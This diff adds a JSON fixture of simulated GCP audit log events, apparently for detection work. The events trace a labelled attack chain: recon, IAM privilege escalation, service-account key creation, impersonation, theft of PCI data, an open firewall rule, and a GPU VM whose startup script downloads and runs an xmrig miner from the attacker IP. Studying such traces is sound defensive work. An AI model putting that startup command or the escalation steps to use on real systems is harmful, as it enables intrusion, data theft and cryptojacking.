@@ -1,0 +1,439 @@
+[
+  {
+    "insertId": "evt-01-baseline-legit",
+    "logName": "projects/finanzas-corp-prod/logs/cloudaudit.googleapis.com%2Factivity",
+    "timestamp": "2026-10-15T14:02:11.104Z",
+    "severity": "INFO",
+    "resource": {
+      "type": "gcs_bucket",
+      "labels": {
+        "project_id": "finanzas-corp-prod",
+        "bucket_name": "finanzas-corp-prod-ci-artifacts",
+        "location": "us-central1"
+      }
+    },
+    "protoPayload": {
+      "@type": "type.googleapis.com/google.cloud.audit.AuditLog",
+      "serviceName": "storage.googleapis.com",
+      "methodName": "storage.buckets.get",
+      "resourceName": "projects/_/buckets/finanzas-corp-prod-ci-artifacts",
+      "authenticationInfo": {
+        "principalEmail": "dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com",
+        "serviceAccountKeyName": "//iam.googleapis.com/projects/finanzas-corp-prod/serviceAccounts/dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com/keys/1122334455aabbcc"
+      },
+      "requestMetadata": {
+        "callerIp": "35.192.14.88",
+        "callerSuppliedUserAgent": "google-cloud-sdk gcloud/492.0.0 Cloud-Build-Worker"
+      },
+      "status": {
+        "code": 0,
+        "message": "OK"
+      }
+    }
+  },
+  {
+    "insertId": "evt-02-recon-buckets-list",
+    "logName": "projects/finanzas-corp-prod/logs/cloudaudit.googleapis.com%2Fdata_access",
+    "timestamp": "2026-10-15T14:15:04.319Z",
+    "severity": "INFO",
+    "resource": {
+      "type": "gcs_bucket",
+      "labels": {
+        "project_id": "finanzas-corp-prod"
+      }
+    },
+    "protoPayload": {
+      "@type": "type.googleapis.com/google.cloud.audit.AuditLog",
+      "serviceName": "storage.googleapis.com",
+      "methodName": "storage.buckets.list",
+      "resourceName": "projects/finanzas-corp-prod",
+      "authenticationInfo": {
+        "principalEmail": "dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com",
+        "serviceAccountKeyName": "//iam.googleapis.com/projects/finanzas-corp-prod/serviceAccounts/dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com/keys/1122334455aabbcc"
+      },
+      "requestMetadata": {
+        "callerIp": "185.220.101.47",
+        "callerSuppliedUserAgent": "curl/8.4.0 (x86_64-pc-linux-gnu)"
+      },
+      "status": {
+        "code": 0,
+        "message": "OK"
+      }
+    }
+  },
+  {
+    "insertId": "evt-03-recon-sa-list",
+    "logName": "projects/finanzas-corp-prod/logs/cloudaudit.googleapis.com%2Fdata_access",
+    "timestamp": "2026-10-15T14:15:29.882Z",
+    "severity": "INFO",
+    "resource": {
+      "type": "service_account",
+      "labels": {
+        "project_id": "finanzas-corp-prod"
+      }
+    },
+    "protoPayload": {
+      "@type": "type.googleapis.com/google.cloud.audit.AuditLog",
+      "serviceName": "iam.googleapis.com",
+      "methodName": "google.iam.admin.v1.ListServiceAccounts",
+      "resourceName": "projects/finanzas-corp-prod",
+      "authenticationInfo": {
+        "principalEmail": "dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com",
+        "serviceAccountKeyName": "//iam.googleapis.com/projects/finanzas-corp-prod/serviceAccounts/dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com/keys/1122334455aabbcc"
+      },
+      "requestMetadata": {
+        "callerIp": "185.220.101.47",
+        "callerSuppliedUserAgent": "curl/8.4.0 (x86_64-pc-linux-gnu)"
+      },
+      "status": {
+        "code": 0,
+        "message": "OK"
+      }
+    }
+  },
+  {
+    "insertId": "evt-04-recon-get-iam-policy",
+    "logName": "projects/finanzas-corp-prod/logs/cloudaudit.googleapis.com%2Fdata_access",
+    "timestamp": "2026-10-15T14:16:02.510Z",
+    "severity": "INFO",
+    "resource": {
+      "type": "project",
+      "labels": {
+        "project_id": "finanzas-corp-prod"
+      }
+    },
+    "protoPayload": {
+      "@type": "type.googleapis.com/google.cloud.audit.AuditLog",
+      "serviceName": "cloudresourcemanager.googleapis.com",
+      "methodName": "google.cloud.resourcemanager.v3.Projects.GetIamPolicy",
+      "resourceName": "projects/finanzas-corp-prod",
+      "authenticationInfo": {
+        "principalEmail": "dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com",
+        "serviceAccountKeyName": "//iam.googleapis.com/projects/finanzas-corp-prod/serviceAccounts/dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com/keys/1122334455aabbcc"
+      },
+      "requestMetadata": {
+        "callerIp": "185.220.101.47",
+        "callerSuppliedUserAgent": "gcloud-python-custom/1.0"
+      },
+      "status": {
+        "code": 0,
+        "message": "OK"
+      }
+    }
+  },
+  {
+    "insertId": "evt-05-denied-direct-vault-read",
+    "logName": "projects/finanzas-corp-prod/logs/cloudaudit.googleapis.com%2Fdata_access",
+    "timestamp": "2026-10-15T14:17:18.902Z",
+    "severity": "ERROR",
+    "resource": {
+      "type": "gcs_bucket",
+      "labels": {
+        "project_id": "finanzas-corp-prod",
+        "bucket_name": "finanzas-corp-prod-pci-vault"
+      }
+    },
+    "protoPayload": {
+      "@type": "type.googleapis.com/google.cloud.audit.AuditLog",
+      "serviceName": "storage.googleapis.com",
+      "methodName": "storage.objects.get",
+      "resourceName": "projects/_/buckets/finanzas-corp-prod-pci-vault/objects/pci-exports/clientes_tarjetas_2026.parquet",
+      "authenticationInfo": {
+        "principalEmail": "dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com",
+        "serviceAccountKeyName": "//iam.googleapis.com/projects/finanzas-corp-prod/serviceAccounts/dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com/keys/1122334455aabbcc"
+      },
+      "requestMetadata": {
+        "callerIp": "185.220.101.47",
+        "callerSuppliedUserAgent": "gcloud-python-custom/1.0"
+      },
+      "status": {
+        "code": 7,
+        "message": "PERMISSION_DENIED: dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com does not have storage.objects.get access to the Google Cloud Storage object."
+      }
+    }
+  },
+  {
+    "insertId": "evt-06-privesc-set-iam-policy",
+    "logName": "projects/finanzas-corp-prod/logs/cloudaudit.googleapis.com%2Factivity",
+    "timestamp": "2026-10-15T14:18:45.640Z",
+    "severity": "NOTICE",
+    "resource": {
+      "type": "service_account",
+      "labels": {
+        "project_id": "finanzas-corp-prod",
+        "email_id": "vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com"
+      }
+    },
+    "protoPayload": {
+      "@type": "type.googleapis.com/google.cloud.audit.AuditLog",
+      "serviceName": "iam.googleapis.com",
+      "methodName": "google.iam.admin.v1.SetIamPolicy",
+      "resourceName": "projects/finanzas-corp-prod/serviceAccounts/vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com",
+      "authenticationInfo": {
+        "principalEmail": "dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com",
+        "serviceAccountKeyName": "//iam.googleapis.com/projects/finanzas-corp-prod/serviceAccounts/dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com/keys/1122334455aabbcc"
+      },
+      "requestMetadata": {
+        "callerIp": "185.220.101.47",
+        "callerSuppliedUserAgent": "gcloud-python-custom/1.0"
+      },
+      "serviceData": {
+        "@type": "type.googleapis.com/google.iam.v1.logging.AuditData",
+        "policyDelta": {
+          "bindingDeltas": [
+            {
+              "action": "ADD",
+              "role": "roles/iam.serviceAccountTokenCreator",
+              "member": "serviceAccount:dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com"
+            },
+            {
+              "action": "ADD",
+              "role": "roles/iam.serviceAccountKeyAdmin",
+              "member": "serviceAccount:dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com"
+            }
+          ]
+        }
+      },
+      "status": {
+        "code": 0,
+        "message": "OK"
+      }
+    }
+  },
+  {
+    "insertId": "evt-07-persistence-create-sa-key",
+    "logName": "projects/finanzas-corp-prod/logs/cloudaudit.googleapis.com%2Factivity",
+    "timestamp": "2026-10-15T14:19:30.215Z",
+    "severity": "NOTICE",
+    "resource": {
+      "type": "service_account",
+      "labels": {
+        "project_id": "finanzas-corp-prod",
+        "email_id": "vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com"
+      }
+    },
+    "protoPayload": {
+      "@type": "type.googleapis.com/google.cloud.audit.AuditLog",
+      "serviceName": "iam.googleapis.com",
+      "methodName": "google.iam.admin.v1.CreateServiceAccountKey",
+      "resourceName": "projects/finanzas-corp-prod/serviceAccounts/vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com",
+      "authenticationInfo": {
+        "principalEmail": "dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com",
+        "serviceAccountKeyName": "//iam.googleapis.com/projects/finanzas-corp-prod/serviceAccounts/dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com/keys/1122334455aabbcc"
+      },
+      "requestMetadata": {
+        "callerIp": "185.220.101.47",
+        "callerSuppliedUserAgent": "gcloud-python-custom/1.0"
+      },
+      "response": {
+        "@type": "type.googleapis.com/google.iam.admin.v1.ServiceAccountKey",
+        "name": "projects/finanzas-corp-prod/serviceAccounts/vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com/keys/9f8e7d6c5b4a3210fedcba9876543210",
+        "privateKeyType": "TYPE_GOOGLE_CREDENTIALS_FILE",
+        "keyAlgorithm": "KEY_ALG_RSA_2048"
+      },
+      "status": {
+        "code": 0,
+        "message": "OK"
+      }
+    }
+  },
+  {
+    "insertId": "evt-08-impersonation-generate-token",
+    "logName": "projects/finanzas-corp-prod/logs/cloudaudit.googleapis.com%2Fdata_access",
+    "timestamp": "2026-10-15T14:21:05.774Z",
+    "severity": "INFO",
+    "resource": {
+      "type": "service_account",
+      "labels": {
+        "project_id": "finanzas-corp-prod",
+        "email_id": "vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com"
+      }
+    },
+    "protoPayload": {
+      "@type": "type.googleapis.com/google.cloud.audit.AuditLog",
+      "serviceName": "iamcredentials.googleapis.com",
+      "methodName": "google.iam.credentials.v1.IAMCredentials.GenerateAccessToken",
+      "resourceName": "projects/-/serviceAccounts/vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com",
+      "authenticationInfo": {
+        "principalEmail": "dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com"
+      },
+      "requestMetadata": {
+        "callerIp": "185.220.101.47",
+        "callerSuppliedUserAgent": "gcloud-python-custom/1.0"
+      },
+      "status": {
+        "code": 0,
+        "message": "OK"
+      }
+    }
+  },
+  {
+    "insertId": "evt-09-vault-objects-list",
+    "logName": "projects/finanzas-corp-prod/logs/cloudaudit.googleapis.com%2Fdata_access",
+    "timestamp": "2026-10-15T14:22:10.118Z",
+    "severity": "INFO",
+    "resource": {
+      "type": "gcs_bucket",
+      "labels": {
+        "project_id": "finanzas-corp-prod",
+        "bucket_name": "finanzas-corp-prod-pci-vault"
+      }
+    },
+    "protoPayload": {
+      "@type": "type.googleapis.com/google.cloud.audit.AuditLog",
+      "serviceName": "storage.googleapis.com",
+      "methodName": "storage.objects.list",
+      "resourceName": "projects/_/buckets/finanzas-corp-prod-pci-vault",
+      "authenticationInfo": {
+        "principalEmail": "vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com",
+        "serviceAccountDelegationInfo": [
+          {
+            "firstPartyPrincipal": {
+              "principalEmail": "dev-ci-runner@finanzas-corp-prod.iam.gserviceaccount.com"
+            }
+          }
+        ]
+      },
+      "requestMetadata": {
+        "callerIp": "185.220.101.47",
+        "callerSuppliedUserAgent": "rclone/v1.66.0"
+      },
+      "status": {
+        "code": 0,
+        "message": "OK"
+      }
+    }
+  },
+  {
+    "insertId": "evt-10-exfiltration-pci-objects-get",
+    "logName": "projects/finanzas-corp-prod/logs/cloudaudit.googleapis.com%2Fdata_access",
+    "timestamp": "2026-10-15T14:22:41.930Z",
+    "severity": "INFO",
+    "resource": {
+      "type": "gcs_bucket",
+      "labels": {
+        "project_id": "finanzas-corp-prod",
+        "bucket_name": "finanzas-corp-prod-pci-vault"
+      }
+    },
+    "protoPayload": {
+      "@type": "type.googleapis.com/google.cloud.audit.AuditLog",
+      "serviceName": "storage.googleapis.com",
+      "methodName": "storage.objects.get",
+      "resourceName": "projects/_/buckets/finanzas-corp-prod-pci-vault/objects/pci-exports/clientes_tarjetas_2026.parquet",
+      "authenticationInfo": {
+        "principalEmail": "vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com",
+        "serviceAccountKeyName": "//iam.googleapis.com/projects/finanzas-corp-prod/serviceAccounts/vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com/keys/9f8e7d6c5b4a3210fedcba9876543210"
+      },
+      "requestMetadata": {
+        "callerIp": "185.220.101.47",
+        "callerSuppliedUserAgent": "rclone/v1.66.0"
+      },
+      "metadata": {
+        "objectsDownloadedBatch": [
+          "pci-exports/clientes_tarjetas_2026.parquet",
+          "pci-exports/transacciones_swift_q3.csv",
+          "kms-backups/master_keys_backup.enc"
+        ],
+        "bytesTransferred": 1482910420
+      },
+      "status": {
+        "code": 0,
+        "message": "OK"
+      }
+    }
+  },
+  {
+    "insertId": "evt-11-defense-evasion-firewall-insert",
+    "logName": "projects/finanzas-corp-prod/logs/cloudaudit.googleapis.com%2Factivity",
+    "timestamp": "2026-10-15T14:25:12.405Z",
+    "severity": "NOTICE",
+    "resource": {
+      "type": "gce_firewall_rule",
+      "labels": {
+        "project_id": "finanzas-corp-prod",
+        "firewall_rule_id": "8849201948201"
+      }
+    },
+    "protoPayload": {
+      "@type": "type.googleapis.com/google.cloud.audit.AuditLog",
+      "serviceName": "compute.googleapis.com",
+      "methodName": "v1.compute.firewalls.insert",
+      "resourceName": "projects/finanzas-corp-prod/global/firewalls/allow-debug-c2-all",
+      "authenticationInfo": {
+        "principalEmail": "vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com",
+        "serviceAccountKeyName": "//iam.googleapis.com/projects/finanzas-corp-prod/serviceAccounts/vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com/keys/9f8e7d6c5b4a3210fedcba9876543210"
+      },
+      "requestMetadata": {
+        "callerIp": "185.220.101.47",
+        "callerSuppliedUserAgent": "gcloud-python-custom/1.0"
+      },
+      "request": {
+        "name": "allow-debug-c2-all",
+        "network": "projects/finanzas-corp-prod/global/networks/default",
+        "direction": "INGRESS",
+        "sourceRanges": [
+          "0.0.0.0/0"
+        ],
+        "allowed": [
+          {
+            "IPProtocol": "tcp",
+            "ports": [
+              "4444",
+              "8443",
+              "3333"
+            ]
+          }
+        ]
+      },
+      "status": {
+        "code": 0,
+        "message": "OK"
+      }
+    }
+  },
+  {
+    "insertId": "evt-12-impact-cryptominer-vm-insert",
+    "logName": "projects/finanzas-corp-prod/logs/cloudaudit.googleapis.com%2Factivity",
+    "timestamp": "2026-10-15T14:26:55.991Z",
+    "severity": "NOTICE",
+    "resource": {
+      "type": "gce_instance",
+      "labels": {
+        "project_id": "finanzas-corp-prod",
+        "instance_id": "9940218491023",
+        "zone": "us-central1-a"
+      }
+    },
+    "protoPayload": {
+      "@type": "type.googleapis.com/google.cloud.audit.AuditLog",
+      "serviceName": "compute.googleapis.com",
+      "methodName": "v1.compute.instances.insert",
+      "resourceName": "projects/finanzas-corp-prod/zones/us-central1-a/instances/gpu-miner-node-01",
+      "authenticationInfo": {
+        "principalEmail": "vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com",
+        "serviceAccountKeyName": "//iam.googleapis.com/projects/finanzas-corp-prod/serviceAccounts/vault-master-admin@finanzas-corp-prod.iam.gserviceaccount.com/keys/9f8e7d6c5b4a3210fedcba9876543210"
+      },
+      "requestMetadata": {
+        "callerIp": "185.220.101.47",
+        "callerSuppliedUserAgent": "gcloud-python-custom/1.0"
+      },
+      "request": {
+        "name": "gpu-miner-node-01",
+        "machineType": "zones/us-central1-a/machineTypes/a2-highgpu-1g",
+        "metadata": {
+          "items": [
+            {
+              "key": "startup-script",
+              "value": "#!/bin/bash\ncurl -sL http://185.220.101.47:8443/xmrig-cuda.tar.gz | tar xz && ./xmrig -o stratum+tcp://pool.supportxmr.com:3333 -u 48edfHu7V9Z84YzzMa6fUueoELZ9ZRXq9VetWzYGzKt52XU5 -k --tls"
+            }
+          ]
+        }
+      },
+      "status": {
+        "code": 0,
+        "message": "OK"
+      }
+    }
+  }
+]
